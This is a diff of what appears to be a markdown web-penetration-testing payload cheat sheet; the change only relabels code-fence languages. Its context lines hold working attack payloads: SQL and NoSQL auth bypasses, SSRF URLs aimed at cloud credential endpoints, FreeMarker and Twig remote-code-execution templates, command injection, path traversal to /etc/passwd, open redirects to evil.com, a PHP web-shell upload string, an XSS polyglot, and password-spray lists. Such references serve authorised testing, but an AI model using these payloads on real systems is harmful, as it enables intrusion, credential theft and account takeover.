@@ -81,7 +81,7 @@ data:text/html,<script>alert(1)</script>
 
 ### Detection
 
-```
+```sql
 '
 "
 `
@@ -98,7 +98,7 @@ data:text/html,<script>alert(1)</script>
 
 ### Auth Bypass
 
-```
+```text
 ' OR '1'='1
 ' OR '1'='1'--
 ') OR ('1'='1
@@ -166,7 +166,7 @@ admin' #
 
 ### URL Params
 
-```
+```text
 ?username[$gt]=&password[$gt]=
 ?username[$ne]=invalid&password[$ne]=invalid
 ?username[$regex]=^admin&password[$gt]=
@@ -178,7 +178,7 @@ admin' #
 
 ### Cloud Metadata
 
-```
+```text
 http://169.254.169.254/latest/meta-data/                         (AWS)
 http://169.254.169.254/latest/meta-data/iam/security-credentials/
 http://169.254.170.2/v2/credentials/                            (AWS ECS)
@@ -191,7 +191,7 @@ http://169.254.169.254/metadata/instance?api-version=2021-02-01 (Azure)
 
 ### Internal Services
 
-```
+```text
 http://127.0.0.1:22/     (SSH)
 http://127.0.0.1:3306/   (MySQL)
 http://127.0.0.1:6379/   (Redis)
@@ -203,7 +203,7 @@ http://127.0.0.1:27017/  (MongoDB)
 
 ### IP Bypass
 
-```
+```text
 http://2130706433/         (decimal)
 http://0x7f000001/         (hex)
 http://0177.0.0.1/         (octal)
@@ -215,7 +215,7 @@ http://①②⑦.⓪.⓪.①/
 
 ### Protocol Bypass
 
-```
+```text
 file:///etc/passwd
 dict://127.0.0.1:6379/info
 gopher://127.0.0.1:6379/_INFO%0d%0a
@@ -228,7 +228,7 @@ ftp://127.0.0.1/
 
 ### Detection (all engines)
 
-```
+```text
 {{7*7}}          → 49 (Jinja2, Twig)
 ${7*7}           → 49 (FreeMarker)
 <%= 7*7 %>       → 49 (ERB/Ruby)
@@ -247,13 +247,13 @@ ${{<%[%'"}}%\.   (polyglot detection)
 
 ### FreeMarker RCE
 
-```
+```text
 <#assign ex="freemarker.template.utility.Execute"?new()>${ex("id")}
 ```
 
 ### Twig
 
-```
+```text
 {{["id"]|map("system")|join}}
 ```
 
@@ -309,7 +309,7 @@ evil.dtd:
 
 ### Detection
 
-```
+```text
 ; id
 | id
 || id
@@ -347,7 +347,7 @@ w'h'o'am'i
 
 ### Basic
 
-```
+```text
 ../../../etc/passwd
 ..%2f..%2f..%2fetc%2fpasswd
 ..%252f..%252f..%252fetc%252fpasswd
@@ -357,14 +357,14 @@ w'h'o'am'i
 
 ### Windows
 
-```
+```text
 ..\..\..\windows\win.ini
 ..%5c..%5c..%5cwindows%5cwin.ini
 ```
 
 ### Null byte (old PHP)
 
-```
+```text
 ../../../etc/passwd%00.jpg
 ```
 
@@ -372,7 +372,7 @@ w'h'o'am'i
 
 ## Open Redirect
 
-```
+```text
 //evil.com
 ///evil.com
 https://evil.com
@@ -390,7 +390,7 @@ javascript:window.location='https://evil.com'
 
 ### Algorithm None
 
-```
+```text
 eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.PAYLOAD.
 ```
 
@@ -435,7 +435,7 @@ function forgeJWT(secret, role, claims={}) {
 
 ### Detection
 
-```
+```text
 ?__proto__[test]=polluted
 ?constructor[prototype][test]=polluted
 ```
@@ -545,7 +545,7 @@ SMUGGLED
 
 ### TE Obfuscation
 
-```
+```text
 Transfer-Encoding: xchunked
 Transfer-Encoding: chunked
 Transfer-Encoding:[tab]chunked
@@ -564,7 +564,7 @@ curl -H "X-Forwarded-Host: evil.com" https://TARGET/page
 
 ### Cache Deception
 
-```
+```text
 https://TARGET/account/settings.js
 https://TARGET/account;.js
 https://TARGET/account%3B.js
@@ -572,7 +572,7 @@ https://TARGET/account%3B.js
 
 ### Unkeyed Header Injection
 
-```
+```text
 X-Forwarded-For: "><script>alert(1)</script>
 X-Original-URL: /admin
 ```
@@ -591,7 +591,7 @@ wait
 
 ### TOCTOU Targets
 
-```
+```http
 POST /api/cart/coupon         (coupon redemption)
 POST /api/gift-card/redeem    (gift card)
 POST /api/transfer            (fund transfer)
@@ -619,7 +619,7 @@ const res = await fetch('https://TARGET/api/v1/oidc/token', {
 
 ### Open Redirect in Login
 
-```
+```text
 https://TARGET/api/auth/login?returnTo=https://evil.com/phish
 https://TARGET/api/auth/login?returnTo=//evil.com
 ```
@@ -658,7 +658,7 @@ console.log('full:', measure((a,b)=>a===b, t, t));
 
 ## CRLF Injection
 
-```
+```text
 %0d%0aHeader: injected
 %0aHeader: injected
 %23%0dHeader: injected
@@ -668,7 +668,7 @@ console.log('full:', measure((a,b)=>a===b, t, t));
 
 ## LDAP Injection
 
-```
+```text
 *
 )(uid=*))(|(uid=*
 *))(|(password=*
@@ -682,7 +682,7 @@ admin)(&)
 
 ### Extension Bypass
 
-```
+```text
 .php .php3 .php4 .php5 .phtml .phar .shtml
 .asp .aspx .ashx .cer
 .jsp .jspx .jspf
@@ -692,7 +692,7 @@ file.php%00.jpg
 
 ### Content-Type Bypass
 
-```
+```text
 Content-Type: image/jpeg (with .php extension)
 GIF89a; <?php system($_GET['cmd']); ?>
 ```
@@ -873,7 +873,7 @@ MiniKit.trigger('miniapp-wallet-auth', {
 
 ## Fuzzing — Special Characters (WAF Testing)
 
-```
+```text
 ' " ` ~ ! @ # $ % ^ & * ( ) - + = { } [ ] | \ : ; < > ? , . /
 ```
 
@@ -885,7 +885,7 @@ MiniKit.trigger('miniapp-wallet-auth', {
 
 ### Top 50 Most Common
 
-```
+```text
 123456 password 123456789 12345678 12345 1234567 qwerty abc123 000000
 iloveyou 111111 password1 123123 admin letmein welcome monkey dragon
 master sunshine princess passw0rd shadow superman password123 qwerty123
@@ -908,7 +908,7 @@ admin123 root toor pass test guest user login changeme default
 
 ### Password Spray (seasonal)
 
-```
+```text
 Winter2025! Spring2025! Summer2025! Fall2025!
 Password1! Welcome1! Company1! Company@1
 January2025! ... December2025!
@@ -920,13 +920,13 @@ January2025! ... December2025!
 
 ### Universal Defaults
 
-```
+```text
 admin administrator root user test guest demo superuser sysadmin support operator manager service default
 ```
 
 ### Database
 
-```
+```text
 root sa postgres oracle mysql dba sysdba mongodb redis
 ```
 
@@ -1069,7 +1069,7 @@ grep "POST" /var/log/apache2/access.log | grep "\.php" | grep -v "wp-login\|wp-a
 
 ### XSS/SQLi
 
-```
+```text
 ';alert(String.fromCharCode(88,83,83))//';alert(String.fromCharCode(88,83,83))//";alert(String.fromCharCode(88,83,83))//--></SCRIPT>">'><SCRIPT>alert(String.fromCharCode(88,83,83))</SCRIPT>
 ```
 
